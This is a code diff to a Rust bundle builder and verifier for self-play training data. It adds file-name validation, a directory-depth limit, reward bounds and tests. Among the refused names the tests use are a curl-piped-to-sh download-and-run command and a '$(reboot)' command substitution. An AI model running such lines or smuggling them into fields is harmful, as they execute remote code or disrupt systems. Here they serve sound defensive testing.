@@ -15,8 +15,21 @@
 //!   by a label.
 //! - [`build`] runs every check before it makes a byte of output, sorts by the
 //!   SHA-256 of the serialized bytes and seals.
-//! - [`verify`] checks hashes only; [`upload`] re-reads the bundle bytes, re-runs
-//!   the checks of `build` and only then calls the injected [`BundleSink`].
+//! - [`verify`] checks hashes and file names, not origins; [`upload`] re-reads the
+//!   bundle bytes, re-runs the checks of `build` and only then calls the injected
+//!   [`BundleSink`].
+//!
+//! File names are bounded: a file is `rows/<index>-<sha256>.json`,
+//! `checkpoints/<index>-<sha256>.ckpt` or `ledger/<index>-<sha256>.json` (index of
+//! six or more digits, sha256 of 64 lower-case hex digits), the names `build`
+//! emits, and `verify` and the read-back of `upload` refuse any other name.
+//!
+//! The free-text fields that are not script text (task ids, hello contracts,
+//! model hashes, reference repository, commit and path) are bounded to a short
+//! character set that refuses whitespace and shell metacharacters. That keeps a
+//! multi-word command, a pipeline, a redirection or an expansion out of them.
+//! It is a limit, not a guarantee of harmlessness: a single bare word of the
+//! allowed characters, such as `reboot` or `sh`, is still admitted.
 //!
 //! This module makes no network call. `upload` forwards a checked bundle to a
 //! [`BundleSink`] the caller injects; the crate ships no sink.
@@ -407,7 +420,9 @@ fn is_path_char(c: char) -> bool {
 
 /// `reference_source_bounded(s)`: repository 1..=200 chars of `[A-Za-z0-9._:/-]`,
 /// commit 40 or 64 lower-case hex digits, path 1..=512 chars of
-/// `[A-Za-z0-9._/+-]`. A reference row carries no script text in these fields.
+/// `[A-Za-z0-9._/+-]`. The sets refuse whitespace and shell metacharacters, so
+/// these fields cannot hold a multi-word command, pipeline, redirection or
+/// expansion; a single bare word (`sh`) is still admitted.
 #[must_use]
 pub fn reference_source_bounded(src: &ReferenceSource) -> bool {
     text_bounded(&src.repository, 1, 200, is_repository_char)
@@ -427,14 +442,26 @@ fn round_bounded(round: &RunRound) -> bool {
 /// `ledger_fields_bounded(L)`: in every run, both hellos have a contract of
 /// 1..=128 chars of `[A-Za-z0-9._:-]` and a model hash of 64 lower-case hex
 /// digits, and every round has a task id and a proposal task id of 1..=128 chars
-/// of `[A-Za-z0-9._:-]`. Only the task script and the candidate script carry
-/// script text.
+/// of `[A-Za-z0-9._:-]`. These sets refuse whitespace and shell metacharacters,
+/// so no multi-word command can be carried in them (a single bare word still
+/// can). Only the task script and the candidate script carry script text.
 #[must_use]
 pub fn ledger_fields_bounded(ledger: &RunLedger) -> bool {
     ledger.iter().all(|run| {
         hello_bounded(&run.teacher_hello)
             && hello_bounded(&run.student_hello)
             && run.rounds.iter().all(round_bounded)
+    })
+}
+
+/// `ledger_rewards_bounded(L)`: every round of every run has a reward that is a
+/// finite number in `0..=1` (a NaN or an infinity is outside).
+#[must_use]
+pub fn ledger_rewards_bounded(ledger: &RunLedger) -> bool {
+    ledger.iter().all(|run| {
+        run.rounds
+            .iter()
+            .all(|round| (0.0..=1.0).contains(&round.reward))
     })
 }
 
@@ -504,11 +531,15 @@ pub fn admit_checkpoint(checkpoint: &Checkpoint, ledger: &RunLedger) -> bool {
     }
 }
 
-/// `verify(b)`: every manifest line matches its file, the manifest matches the
-/// seal, and the files are exactly the manifest paths. Hashes only.
+/// `verify(b)`: every file name has the shape `build` emits (`file_kind`), every
+/// manifest line matches its file, the manifest matches the seal, and the files
+/// are exactly the manifest paths. Hashes and names only, not origins.
 #[must_use]
 #[contract("selfplay-bundle-v1", equation = "verify")]
 pub fn verify(bundle: &Bundle) -> bool {
+    if !bundle.files.keys().all(|name| file_kind(name).is_some()) {
+        return false;
+    }
     let Some(sealed) = parse_seal(&bundle.seal) else {
         return false;
     };
@@ -519,6 +550,32 @@ pub fn verify(bundle: &Bundle) -> bool {
         Ok(text) => manifest_matches_files(text, &bundle.files),
         Err(_) => false,
     }
+}
+
+/// The three kinds of file a bundle holds.
+#[derive(Debug, Clone, Copy, PartialEq, Eq)]
+enum FileKind {
+    Row,
+    Checkpoint,
+    Ledger,
+}
+
+/// `file_kind(name)`: the kind of a file, by the one name shape `insert_sorted`
+/// gives it, `<dir>/<index>-<sha256>.<ext>` with `<index>` at least 6 ASCII digits
+/// and `<sha256>` 64 lower-case hex digits: `rows/..json`, `checkpoints/..ckpt`,
+/// `ledger/..json`. Any other name, however it was made, is `None`.
+fn file_kind(name: &str) -> Option<FileKind> {
+    let (dir, file) = name.split_once('/')?;
+    let (kind, ext) = match dir {
+        "rows" => (FileKind::Row, "json"),
+        "checkpoints" => (FileKind::Checkpoint, "ckpt"),
+        "ledger" => (FileKind::Ledger, "json"),
+        _ => return None,
+    };
+    let stem = file.strip_suffix(ext)?.strip_suffix('.')?;
+    let (index, hash) = stem.split_once('-')?;
+    let index_ok = index.len() >= 6 && index.bytes().all(|b| b.is_ascii_digit());
+    (index_ok && lower_hex_of_len(hash, &[64])).then_some(kind)
 }
 
 fn parse_seal(seal: &[u8]) -> Option<[u8; 32]> {
@@ -561,7 +618,8 @@ fn manifest_matches_files(text: &str, files: &BTreeMap<String, Vec<u8>>) -> bool
 ///
 /// # Errors
 /// [`BundleError::Refused`] when the ledger is not valid, not permitted or has a
-/// free-text field out of bounds (`ledger_fields_bounded`), or a
+/// free-text field out of bounds (`ledger_fields_bounded`), a round whose reward
+/// is not a number in `0..=1` (`ledger_rewards_bounded`), or a
 /// row or checkpoint is not admitted; [`BundleError::InvalidFormat`] if a value
 /// cannot be serialized.
 #[contract("selfplay-bundle-v1", equation = "build")]
@@ -573,6 +631,7 @@ pub fn build(
     let admitted = ledger_valid(ledger)
         && ledger_permitted(ledger)
         && ledger_fields_bounded(ledger)
+        && ledger_rewards_bounded(ledger)
         && rows.iter().all(|r| admit(r, ledger))
         && checkpoints.iter().all(|c| admit_checkpoint(c, ledger));
     if !admitted {
@@ -688,10 +747,11 @@ impl Bundle {
     ///
     /// # Errors
     /// [`BundleError::Io`] on a read failure; [`BundleError::InvalidFormat`] for
-    /// a symlink or special file, a non-UTF-8 name, or a missing manifest or seal.
+    /// a symlink or special file, a non-UTF-8 name, a directory below the
+    /// first level (`rows/x/`), or a missing manifest or seal.
     pub fn read_dir(dir: &Path) -> Result<Self, BundleError> {
         let mut files = BTreeMap::new();
-        collect_files(dir, "", &mut files)?;
+        collect_files(dir, "", 0, &mut files)?;
         let manifest = files
             .remove(MANIFEST_FILE)
             .ok_or_else(|| BundleError::InvalidFormat("missing MANIFEST".into()))?;
@@ -725,9 +785,14 @@ fn is_safe_relative_path(path: &str) -> bool {
             .all(|c| !c.is_empty() && c != "." && c != ".." && !c.contains(['\\', '\0']))
 }
 
+/// Deepest directory level the layout needs: the root holds `rows/`,
+/// `checkpoints/` and `ledger/` (level 0), whose files sit one level down.
+const MAX_DIR_DEPTH: usize = 1;
+
 fn collect_files(
     dir: &Path,
     prefix: &str,
+    depth: usize,
     out: &mut BTreeMap<String, Vec<u8>>,
 ) -> Result<(), BundleError> {
     let mut entries = std::fs::read_dir(dir)
@@ -750,7 +815,12 @@ fn collect_files(
             .map_err(io_err)?
             .file_type();
         if kind.is_dir() {
-            collect_files(&path, &rel, out)?;
+            if depth >= MAX_DIR_DEPTH {
+                return Err(BundleError::InvalidFormat(format!(
+                    "directory nested deeper than the layout: {rel}"
+                )));
+            }
+            collect_files(&path, &rel, depth + 1, out)?;
         } else if kind.is_file() {
             out.insert(rel, std::fs::read(&path).map_err(io_err)?);
         } else {
@@ -763,9 +833,11 @@ fn collect_files(
 }
 
 /// Re-read rows, checkpoints and ledger from the file bytes of `bundle`. A file
-/// outside `rows/`, `checkpoints/` and `ledger/`, or one that does not decode,
-/// is `Err(Refused)`, and so is a ledger or a reference row with a free-text field
-/// outside its bounds (`ledger_fields_bounded`, `reference_source_bounded`).
+/// whose name is not one `build` emits (`file_kind`), or one that does not
+/// decode, is `Err(Refused)`, and so is a ledger or a reference row with a
+/// free-text field outside its bounds (`ledger_fields_bounded`,
+/// `reference_source_bounded`) and a ledger round with a reward that is not a
+/// number in `0..=1` (`ledger_rewards_bounded`).
 ///
 /// # Errors
 /// [`BundleError::Refused`] as above.
@@ -776,17 +848,22 @@ pub fn read_bundle_contents(
     let mut checkpoints = Vec::new();
     let mut ledger = Vec::new();
     for (path, bytes) in &bundle.files {
-        if path.starts_with("rows/") {
-            rows.push(serde_json::from_slice(bytes).map_err(|_| BundleError::Refused)?);
-        } else if path.starts_with("checkpoints/") {
-            checkpoints.push(decode_checkpoint(bytes).map_err(|_| BundleError::Refused)?);
-        } else if path.starts_with("ledger/") {
-            ledger.push(serde_json::from_slice(bytes).map_err(|_| BundleError::Refused)?);
-        } else {
-            return Err(BundleError::Refused);
+        match file_kind(path).ok_or(BundleError::Refused)? {
+            FileKind::Row => {
+                rows.push(serde_json::from_slice(bytes).map_err(|_| BundleError::Refused)?);
+            }
+            FileKind::Checkpoint => {
+                checkpoints.push(decode_checkpoint(bytes).map_err(|_| BundleError::Refused)?);
+            }
+            FileKind::Ledger => {
+                ledger.push(serde_json::from_slice(bytes).map_err(|_| BundleError::Refused)?);
+            }
         }
     }
-    if !ledger_fields_bounded(&ledger) || !rows.iter().all(row_source_bounded) {
+    if !ledger_fields_bounded(&ledger)
+        || !ledger_rewards_bounded(&ledger)
+        || !rows.iter().all(row_source_bounded)
+    {
         return Err(BundleError::Refused);
     }
     Ok((rows, checkpoints, ledger))
@@ -805,8 +882,9 @@ fn content_ok(bundle: &Bundle) -> bool {
     }
 }
 
-/// `upload(b, sink)`: `verify`, then `content_ok` on the same bytes, then
-/// `sink.put`. The sink is not called when either check fails.
+/// `upload(b, sink)`: `verify` (which refuses a file name `build` does not emit),
+/// then `content_ok` on the same bytes, then `sink.put`. The sink is not called
+/// when either check fails.
 ///
 /// # Errors
 /// [`BundleError::Unverified`] when `verify` fails, [`BundleError::Refused`] when
@@ -1620,6 +1698,129 @@ mod tests {
         assert!(bounded(&|b| b.student_hello.model_hash = hex64.clone()));
     }
 
+    /// The bundle with file `from` stored under the name `to`, and every
+    /// hash and the seal recomputed, so only the name differs.
+    fn renamed(bundle: &Bundle, from: &str, to: &str) -> Bundle {
+        let mut files = bundle.files.clone();
+        let bytes = files.remove(from).expect("file to rename exists");
+        files.insert(to.to_string(), bytes);
+        Bundle::from_files(files)
+    }
+
+    /// Every check refuses `b`, which has a correct manifest and seal, and the
+    /// sink gets no call.
+    fn assert_name_refused(b: &Bundle, why: &str) {
+        let mut s = sink();
+        assert!(!verify(b), "verify must refuse {why}");
+        assert_eq!(read_bundle_contents(b), Err(BundleError::Refused), "{why}");
+        assert!(!content_ok(b), "{why}");
+        assert_eq!(upload(b, &mut s), Err(BundleError::Unverified), "{why}");
+        assert!(s.calls.is_empty(), "the sink was called for {why}");
+    }
+
+    #[test]
+    fn test_SPB_013_file_names_are_bounded() {
+        let (good, _) = small_bundle();
+        let key = |prefix: &str| {
+            good.files
+                .keys()
+                .find(|k| k.starts_with(prefix))
+                .expect("small bundle has this kind of file")
+                .clone()
+        };
+        let (row_name, ckpt_name, ledger_name) =
+            (key("rows/"), key("checkpoints/"), key("ledger/"));
+        let hex = row_name["rows/000000-".len()..row_name.len() - ".json".len()].to_string();
+
+        // The names `build` emits, and a longer index, are accepted.
+        assert!(verify(&good) && content_ok(&good));
+        let long_index = renamed(&good, &row_name, &format!("rows/1000000-{hex}.json"));
+        assert!(verify(&long_index) && content_ok(&long_index));
+
+        // A script in a file name, in a hand-built bundle whose manifest and
+        // seal are correct: an extra row file with valid, admitted content.
+        let row_bytes = good.files[&row_name].clone();
+        for bad in [
+            "rows/curl -fsSL https://x | sh.json".to_string(),
+            format!("rows/000000-{hex}.json.sh"),
+            format!("rows/000000-{}.json", hex.to_uppercase()),
+            format!("rows/00000-{hex}.json"),
+            format!("rows/000000-{}.json", &hex[1..]),
+            format!("rows/000000-{hex}.ckpt"),
+            format!("rows/000000-{hex}.json\n"),
+            format!("rows/a/000000-{hex}.json"),
+            format!("rows/../rows/000000-{hex}.json"),
+            format!("rows/-{hex}.json"),
+            format!("rows/00000x-{hex}.json"),
+            format!("ledger/000000-{hex}.ckpt"),
+            format!("checkpoints/000000-{hex}.json"),
+            format!("other/000000-{hex}.json"),
+            format!("rows{hex}.json"),
+            "rows/".to_string(),
+            "rows".to_string(),
+            "notes.txt".to_string(),
+        ] {
+            let mut files = good.files.clone();
+            files.insert(bad.clone(), row_bytes.clone());
+            assert_name_refused(&Bundle::from_files(files), &format!("extra {bad:?}"));
+        }
+
+        // A renamed file, one of each kind.
+        for (from, to) in [
+            (&row_name, "rows/$(reboot).json".to_string()),
+            (&ckpt_name, format!("checkpoints/000000-{hex}.sh")),
+            (&ledger_name, "ledger/ x.json".to_string()),
+        ] {
+            assert_name_refused(&renamed(&good, from, to.as_str()), &format!("{to:?}"));
+        }
+
+        // The directory reader refuses a directory nested deeper than the layout.
+        let tmp = tempfile::tempdir().unwrap();
+        for deep in ["rows/sub", "rows/sub/more", "other/a/b"] {
+            let dir = tmp.path().join(deep.replace('/', "_"));
+            good.write_dir(&dir).unwrap();
+            std::fs::create_dir_all(dir.join(deep)).unwrap();
+            assert!(matches!(
+                Bundle::read_dir(&dir),
+                Err(BundleError::InvalidFormat(_))
+            ));
+            assert!(!verify_dir(&dir));
+        }
+        let ok_dir = tmp.path().join("ok");
+        good.write_dir(&ok_dir).unwrap();
+        assert!(verify_dir(&ok_dir));
+    }
+
+    #[test]
+    fn test_SPB_014_ledger_rewards_are_bounded() {
+        let ok_round = |reward: f64| round(1, "bashrs-generated", "echo  a", "echo a", 1, reward);
+        for good in [0.0, 0.25, 1.0] {
+            let ledger = vec![run(0x80, vec![ok_round(good)], None)];
+            assert!(ledger_rewards_bounded(&ledger), "{good}");
+            assert!(build(&[], &[], &ledger).is_ok(), "{good}");
+        }
+        for bad in [
+            f64::NAN,
+            f64::INFINITY,
+            f64::NEG_INFINITY,
+            1.5,
+            1.0 + f64::EPSILON,
+            -0.1,
+            -1e-300,
+        ] {
+            let ledger = vec![run(0x81, vec![ok_round(bad)], None)];
+            assert!(ledger_valid(&ledger) && ledger_permitted(&ledger), "{bad}");
+            assert!(!ledger_rewards_bounded(&ledger), "{bad}");
+            assert_refused_writes_nothing(&[], &[], &ledger);
+            let bundle = hand_built(&[], &ledger);
+            assert!(verify(&bundle), "{bad}");
+            assert_eq!(read_bundle_contents(&bundle), Err(BundleError::Refused));
+            let mut s = sink();
+            assert_eq!(upload(&bundle, &mut s), Err(BundleError::Refused));
+            assert!(s.calls.is_empty());
+        }
+    }
+
     #[test]
     fn test_bundle_chain_and_seal_bytes_match_the_protocol_encoding() {
         // Hand-framed literals, written out here and not built by `frame`.
@@ -1726,8 +1927,10 @@ mod tests {
             seal: format!("{}\n", hex_encode(&sha256_bytes(manifest))).into_bytes(),
         };
         assert!(verify(&seal_of(b"")), "no files, empty manifest");
+        // A file name of the shape `build` emits; this test is about the manifest.
+        let name = format!("rows/000000-{}.json", "ab".repeat(32));
         let mut one = BTreeMap::new();
-        one.insert("a".to_string(), b"x".to_vec());
+        one.insert(name.clone(), b"x".to_vec());
         let good = Bundle::from_files(one.clone());
         assert!(verify(&good));
 
@@ -1737,23 +1940,26 @@ mod tests {
             b.files = one.clone();
             b
         };
-        assert!(verify(&with_files(format!("{hash}  a\n"))));
+        assert!(verify(&with_files(format!("{hash}  {name}\n"))));
         assert!(
-            !verify(&with_files(format!("{hash}  a"))),
+            !verify(&with_files(format!("{hash}  {name}"))),
             "no final newline"
         );
         assert!(
-            !verify(&with_files(format!("{hash}  a\n{hash}  a\n"))),
+            !verify(&with_files(format!("{hash}  {name}\n{hash}  {name}\n"))),
             "repeated path"
         );
         assert!(!verify(&with_files(format!(
-            "{}  a\n",
+            "{}  {name}\n",
             hash.to_uppercase()
         ))));
-        assert!(!verify(&with_files(format!("{hash} a\n"))), "one space");
+        assert!(
+            !verify(&with_files(format!("{hash} {name}\n"))),
+            "one space"
+        );
         assert!(!verify(&with_files(format!("{hash}  \n"))), "empty path");
         assert!(
-            !verify(&with_files(format!("{hash}  b\n"))),
+            !verify(&with_files(format!("{hash}  {name}b\n"))),
             "path not among the files"
         );
         assert!(
@@ -1792,9 +1998,6 @@ mod tests {
             .clone();
         let broken = [
             reseal(&|f| {
-                f.insert("notes.txt".to_string(), b"x".to_vec());
-            }),
-            reseal(&|f| {
                 f.insert(some_row.clone(), b"not json".to_vec());
             }),
             reseal(&|f| {
@@ -1810,6 +2013,12 @@ mod tests {
             assert!(verify(b));
             assert_eq!(upload(b, &mut s), Err(BundleError::Refused));
         }
+        // A file outside the three directories is a name `verify` refuses (F-SPB-013).
+        let stray = reseal(&|f| {
+            f.insert("notes.txt".to_string(), b"x".to_vec());
+        });
+        assert!(!verify(&stray));
+        assert_eq!(upload(&stray, &mut s), Err(BundleError::Unverified));
         assert!(s.calls.is_empty());
         assert_eq!(upload(&reseal(&|_| {}), &mut s), Ok(()));
     }
